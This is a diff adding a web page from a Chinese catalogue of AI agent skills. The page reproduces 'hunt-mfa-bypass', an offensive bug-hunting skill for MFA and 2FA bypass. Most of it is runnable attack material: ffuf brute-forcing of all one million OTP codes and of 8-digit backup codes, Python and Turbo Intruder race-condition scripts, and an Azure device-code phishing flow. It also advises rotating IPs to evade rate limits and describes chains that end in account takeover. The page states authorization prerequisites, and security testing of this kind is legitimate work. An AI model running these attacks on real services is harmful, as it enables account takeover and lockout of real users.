@@ -1,0 +1,197 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt MFA / 2FA bypass — 7 distinct patterns. (1) MFA not enforced on sensitive endpoints (password change, email change accept without MFA challenge), (2) MFA-step skip via direct navigation to post-login URL, (3) MFA-to">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Test with ffuf — all 1M 6-digit codes · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Test with ffuf — all 1M 6-digit codes</h1>
+<p class="lede">Hunt MFA / 2FA bypass — 7 distinct patterns. (1) MFA not enforced on sensitive endpoints (password change, email change accept without MFA challenge), (2) MFA-step skip via direct navigation to post-login URL, (3) MFA-to</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-mfa-bypass-d348119dd4/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-mfa-bypass-d348119dd4-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-mfa-bypass/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-mfa-bypass/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Hunting auth bypass, MFA flows, chaining primitives toward ATO.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>ffuf</code>, <code>jq</code>, <code>proxychains</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Test with ffuf — all 1M 6-digit codes
+ffuf -u &quot;https://target.com/api/verify-otp&quot; \
+  -X POST -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Cookie: session=YOUR_SESSION&quot; \
+  -d &#x27;{&quot;otp&quot;:&quot;FUZZ&quot;}&#x27; \
+  -w &lt;(seq -w 000000 999999) \
+  -fc 400,429 -t 5
+# -t 5 (slow down) — aggressive rates get 429 or ban</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>19. MFA / 2FA BYPASS</h4><blockquote><p>Growing bug class — 7 distinct patterns. Pays High/Critical when it enables ATO without prior session.</p></blockquote><h5>Pattern 1: No Rate Limit on OTP</h5><pre><code class="language-bash"># Test with ffuf — all 1M 6-digit codes
+ffuf -u &quot;https://target.com/api/verify-otp&quot; \
+  -X POST -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Cookie: session=YOUR_SESSION&quot; \
+  -d &#x27;{&quot;otp&quot;:&quot;FUZZ&quot;}&#x27; \
+  -w &lt;(seq -w 000000 999999) \
+  -fc 400,429 -t 5
+# -t 5 (slow down) — aggressive rates get 429 or ban</code></pre><h5>Pattern 2: OTP Not Invalidated After Use</h5><pre><code>1. Login → receive OTP &quot;123456&quot; → enter it → success
+2. Logout → login again with same credentials
+3. Try OTP &quot;123456&quot; again
+4. If accepted → OTP never invalidated = ATO (attacker sniffs OTP once, reuses forever)</code></pre><h5>Pattern 3: Response Manipulation</h5><pre><code>1. Enter wrong OTP → capture response in Burp
+2. Change {&quot;success&quot;:false} → {&quot;success&quot;:true} (or 401 → 200)
+3. Forward → if app proceeds → client-side only MFA check</code></pre><h5>Pattern 4: Skip MFA Step (Workflow Bypass)</h5><pre><code class="language-bash"># After entering password, app sets a &quot;pre-mfa&quot; cookie → redirects to /mfa
+# Test: skip /mfa entirely, access /dashboard directly with pre-mfa cookie
+# If app grants access without MFA = auth flow bypass = Critical
+curl --max-time 30 --connect-timeout 10 -s -b &quot;session=PRE_MFA_SESSION&quot; https://target.com/dashboard</code></pre><h5>Pattern 5: Race on MFA Verification</h5><pre><code class="language-python">import asyncio, aiohttp
+
+async def verify(session, otp):
+    async with session.post(&quot;https://target.com/api/mfa/verify&quot;,
+                            json={&quot;otp&quot;: otp}) as r:
+        return r.status, await r.text()
+
+async def race():
+    cookies = {&quot;session&quot;: &quot;YOUR_SESSION&quot;}
+    async with aiohttp.ClientSession(cookies=cookies) as s:
+        # Fire ~30 concurrent submissions of the SAME OTP to hit the TOCTOU
+        # window before the server marks it used. Two requests are NOT enough —
+        # they almost always resolve sequentially as &quot;already-used&quot; (false negative).
+        # Best done as a single-packet / 20+ HTTP-2-stream attack (Turbo Intruder).
+        results = await asyncio.gather(*[verify(s, &quot;123456&quot;) for _ in range(30)])
+        # Race confirmed if &gt;1 success (or 1 success among many &quot;already-used&quot;).
+        for status, body in results:
+            print(status, body)
+asyncio.run(race())</code></pre><h5>Pattern 6: Backup Code Brute Force</h5><pre><code>Backup codes: typically 8 alphanumeric = 36^8 = ~2.8T (too large)
+BUT: check if backup codes are only 6-8 digits = 1-10M range = feasible with no rate limit
+Also test: can backup codes be reused after exhaustion? Some apps regenerate predictably.</code></pre><h5>Pattern 7: &quot;Remember This Device&quot; Trust Escalation</h5><pre><code>1. Complete MFA once on Device A (attacker&#x27;s browser)
+2. Capture the &quot;remember device&quot; cookie
+3. Present that cookie from a new IP/browser
+4. If MFA skipped = device trust not bound to IP/UA = ATO from any location</code></pre><h5>MFA Chain Escalation</h5><pre><code>Rate limit bypass + no lockout = ATO (Critical)
+Response manipulation = client-side only check = Critical
+Skip MFA step = auth flow bypass = Critical
+OTP reuse = persistent session hijack = High</code></pre><h5>Pattern 8: OAuth Device Code Flow MFA Bypass</h5><pre><code>Device authorization grant (RFC 8628) - skips interactive user-agent,
+meaning MFA challenge is NEVER presented. The device code flow has no
+session where the IdP can enforce an MFA step-up.
+
+Detection:
+  curl --max-time 30 --connect-timeout 10 -s &quot;https://target.com/.well-known/oauth-authorization-server&quot; | jq &quot;.device_authorization_endpoint&quot;
+  # If present -&gt; device code flow enabled; test if MFA is bypassed
+
+Azure exploitation example:
+  1. POST to https://login.microsoftonline.com/&lt;tenant&gt;/oauth2/v2.0/devicecode
+     Body: client_id=&lt;app_id&gt;&amp;scope=user.read%20openid
+     -&gt; Returns device_code, user_code, verification_uri
+  2. Attacker sends user_code to victim via phishing -&gt; victim enters code
+  3. Meanwhile attacker polls: POST https://login.microsoftonline.com/&lt;tenant&gt;/oauth2/v2.0/token
+     Body: grant_type=urn:ietf:params:oauth:grant-type:device_code&amp;device_code=&lt;device_code&gt;&amp;client_id=&lt;app_id&gt;
+  4. On victim approval -&gt; attacker receives access_token + refresh_token
+  5. If app does NOT enforce MFA on device code grant -&gt; token without MFA check</code></pre><h5>Pattern 9: Backup Code Brute Force (ffuf-based)</h5><pre><code>Recovery/backup codes often have lower entropy than advertised - some IdPs
+use sequential or timestamp-seeded codes. Test with ffuf:
+
+  ffuf -u &quot;https://target.com/api/mfa/verify-backup&quot; \
+    -X POST -H &quot;Content-Type: application/json&quot; \
+    -H &quot;Cookie: session=YOUR_SESSION&quot; \
+    -d &#x27;{&quot;backup_code&quot;:&quot;FUZZ&quot;}&#x27; \
+    -w &lt;(seq -w 00000000 99999999) \
+    -fc 400,401,429 -t 10 -p 0.1-0.5
+
+  Key checks:
+  - Purely numeric? 8-digit = 100M (feasible in hours at 5K req/s)
+  - Format-locked? (e.g., &quot;XXXX-XXXX&quot; - hyphen reduces search space)
+  - Per-IP rate limiting? Rotate IPs if per-IP, not per-code
+  - Invalidated after use? If not -&gt; reuse same code for all accounts</code></pre><h5>Pattern 10: MFA via SSO Bypass</h5><pre><code>SSO integrated with MFA at IdP level, but SP-initiated SSO (Service Provider
+initiates SAML/OIDC flow) may skip MFA if IdP does not re-auth:
+
+  1. User authenticates to IdP with password only (no MFA)
+  2. IdP issues SAML assertion or ID token WITHOUT MFA claim (amr != mfa)
+  3. SP trusts assertion without checking acr/amr values -&gt; grants access
+
+Detection:
+  - Check SAML AuthnContextClassRef for expected MFA class
+  - OIDC: decode ID token JWT, check the &quot;amr&quot; claim
+  - If SP accepts tokens without &quot;mfa&quot; in amr -&gt; bypass confirmed
+
+Test: initiate SP login -&gt; intercept SAML/OIDC request -&gt; strip MFA params -&gt;
+forward to IdP. If assertion issued without MFA challenge -&gt; SP grants access</code></pre><h5>Pattern 11: Biometric MFA Bypass</h5><pre><code>Server-side biometric verification (fingerprint scan, face match) where raw
+biometric data or match-result token is sent to server can be replayed.
+
+  1. Intercept biometric submission in Burp (Base64 image or match token)
+  2. Capture the &quot;biometric_verified: true&quot; response or signed assertion
+  3. Replay same payload in new session (different browser/device)
+  4. If accepted without freshness (nonce, timestamp, device binding) -&gt; bypass
+
+Common weak implementations:
+  - Static biometric challenge (not per-session nonce)
+  - JWT result lacking &quot;iat&quot;/&quot;jti&quot; claims -&gt; replayable
+  - Server trusts client-reported &quot;passed&quot; boolean
+
+Detection: capture token, wait 5 min, replay in Burp Repeater. If accepted -&gt;
+no freshness check. POST /api/biometric/verify {&quot;token&quot;:&quot;eyJ...&quot;}</code></pre><h4>Updated Detection Methodology</h4><pre><code>Trace full auth flow in Burp Proxy HTTP history with explicit state transitions:
+
+  1. Credential submission      -&gt;  POST /api/login          -&gt; set-cookie, redirect
+  2. MFA challenge request      -&gt;  GET /mfa/challenge       -&gt; challenge data
+  3. MFA verification           -&gt;  POST /api/mfa/verify     -&gt; auth token/cookie
+  4. Post-MFA resource access   -&gt;  GET /dashboard           -&gt; 200 OK (authed)
+  5. Sensitive action (no MFA)  -&gt;  POST /api/change-password -&gt; 200 (no step-up)
+
+Check each transition:
+  - Can (1-&gt;4) be forced by skipping (2-&gt;3)? (Pattern 4 - workflow bypass)
+  - Does (3) accept the same payload twice? (Pattern 2 - OTP reuse)
+  - Is (3) idempotent under concurrent load? (Pattern 5 - race condition)
+  - Does (5) bypass MFA step-up? (Pattern 1 variant - sensitive endpoint)
+
+JWT audit after each step:
+  for token in $(cat captured_tokens.txt); do
+    echo &quot;$token&quot; | cut -d. -f2 | base64 -d 2&gt;/dev/null | jq &quot;.amr, .acr, .mfa, .auth_time&quot;
+  done
+  # Look for: missing &quot;mfa&quot; claim, stale &quot;auth_time&quot;, missing &quot;amr&quot;:[&quot;mfa&quot;]</code></pre><h4>Turbo Intruder PoC - MFA Race Conditions</h4><pre><code class="language-python">&quot;&quot;&quot;Turbo Intruder script for MFA race-conditions (Pattern 5 - advanced).
+Single-packet attack via HTTP/2 connection reuse - fires 30+ OTP submissions
+in one TCP segment before the server processes any, maximizing TOCTOU.&quot;&quot;&quot;
+
+def queueRequests(target, wordlists):
+    engine = RequestEngine(endpoint=target.endpoint,
+                           concurrentConnections=1,
+                           engine=Engine.BURP2)
+    # Fire 30 parallel OTP submissions on the SAME session
+    for i in range(30):
+        engine.queue(target.req, {&quot;otp&quot;:&quot;123456&quot;}, learn=0)
+
+def handleResponse(req, interesting):
+    table.add(req)
+    if chr(34)+&quot;success&quot;+chr(34)+&quot;:true&quot; in req.response:
+        print(f&quot;[RACE WIN] Request {req.id} succeeded - MFA race confirmed&quot;)
+        print(req.response[:500])</code></pre><h4>Race-Condition Validation Checklist</h4><pre><code>1. Run &gt;=30 parallel requests (2-5 is insufficient - sequential resolution)
+2. Use HTTP/2 single-packet attack (Turbo Intruder BURP2 or Python h2 library)
+3. Confirm &gt;1 requests return {&quot;success&quot;: true} (or 1 success + N &quot;already_used&quot;)
+4. Verify the OTP is consumed afterward (replay should fail)
+5. Document: server-side atomicity gap confirmed - all OTP codes are vulnerable</code></pre><hr><h4>Pitfalls</h4><ul><li><strong>MFA bypass via direct URL access</strong> — navigating to <code>/dashboard</code> after initial login (but before MFA) is the most common bypass. Test all post-login paths.</li><li><strong>Response manipulation</strong> — changing <code>{&quot;mfa_required&quot;:true}</code> to <code>false</code> in the response is a bypass only if the server trusts client-side state.</li><li><strong>MFA code reuse</strong> — if the code can be reused within its validity window, document the window length and number of possible reuses.</li><li><strong>Backup code brute-force</strong> — backup codes are typically 8+ characters. Feasibility depends on rate limiting. Test rate limits before claiming exploitability.</li><li><strong>MFA enrollment without re-authentication</strong> — adding a new MFA device without current password/OTP verification is the finding, not the MFA itself.</li></ul><hr><h4>Verification</h4><ul><li>Every promoted finding states the expected behavior, the observed response, and the negative control that rules out a false positive.</li><li>Impact is demonstrated with the minimum state change necessary; a status code, banner, or scanner label alone is not a finding.</li><li>Requests, responses, UTC timestamps, and tool versions are recorded beneath <code>${OUTPUT_DIR:-./output}</code> so a reviewer can reproduce the claim.</li></ul><hr><h4>Related Skills &amp; Chains</h4><ul><li><strong><code>hunt-ato</code></strong> — MFA bypass is a primitive; ATO is the destination. Chain primitive: cookie theft (via XSS or session-fixation) + password oracle (login response timing/length diff reveals valid passwords without lockout) + no MFA step-up on password-change endpoint = persistent ATO without ever facing the OTP challenge → password rotated, attacker locks victim out.</li><li><strong><code>hunt-race-condition</code></strong> — Pattern 5 (OTP race) lives in race-condition territory; load both skills together. Chain primitive: same 6-digit OTP submitted via 20 parallel HTTP/2 streams (single-packet Turbo Intruder attack) before the server marks it used → 1 success + 19 &quot;already-used&quot; → race window confirmed → attacker doesn&#x27;t need to brute, just guesses once and parallelizes → ATO.</li><li><strong><code>hunt-auth-bypass</code></strong> — MFA-step-skip is auth-flow bypass at the workflow layer. Chain primitive: pre-MFA cookie issued after password step + direct navigation to <code>/dashboard</code> skipping <code>/mfa</code> route + server only middleware-gates <code>/mfa</code> not <code>/dashboard</code> = full post-auth access from password-only state → MFA never enforced because the route gate was misplaced.</li><li><strong><code>hunt-misc</code></strong> — Recovery-code dump via <code>/api/me</code> is a misc-class info disclosure that becomes Critical when chained. Chain primitive: <code>/api/me</code> returns full user object including <code>backup_codes</code> array (plaintext, never rotated) → attacker with any read-IDOR or XSS exfils backup codes → uses one backup code → MFA satisfied → ATO without OTP knowledge.</li><li><strong><code>security-arsenal</code></strong> — Pull the OTP-brute-force payload section (000000-999999 wordlist generator, ffuf rate-limit-evasion patterns with <code>-t 5 -p 0.5-2</code>, distributed-IP rotation via proxychains) and the JWT-token-replay table when &quot;MFA satisfied&quot; claim lives in a JWT claim that can be forged.</li><li><strong><code>triage-validation</code></strong> — Run the Pre-Severity Gate before claiming Critical on an MFA bypass that only works when the attacker already has the password. Standalone MFA bypass is High; chained-with-password-oracle is Critical; chained-with-cookie-theft-only is Critical. The chain question separates the two.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-mfa-bypass">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-mfa-bypass</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 cf4cdde924820ad7f8c80b89b3491e2cbd2056078d659c1ec8265dfddcdbb20a</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
